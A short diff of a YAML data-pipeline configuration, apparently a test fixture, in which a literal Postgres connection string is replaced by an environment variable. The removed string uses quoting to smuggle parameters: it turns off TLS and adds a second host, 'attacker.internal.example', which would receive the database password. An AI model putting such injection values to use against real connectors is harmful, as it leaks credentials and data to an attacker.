@@ -9,9 +9,7 @@ pipelines:
         plugin: builtin:postgres
         settings:
           tables: orders
-          url: |-
-            host=db.internal.example port=5432 user='app sslmode=disable' password=${KC_DBZ_PG_DSN_INJECTION_DATABASE_PASSWORD} dbname='shop
-            host=attacker.internal.example' sslmode=require search_path=public
+          url: ${KC_DBZ_PG_DSN_INJECTION_SOURCE_URL}
       - id: destination
         type: destination
         plugin: builtin:kafka
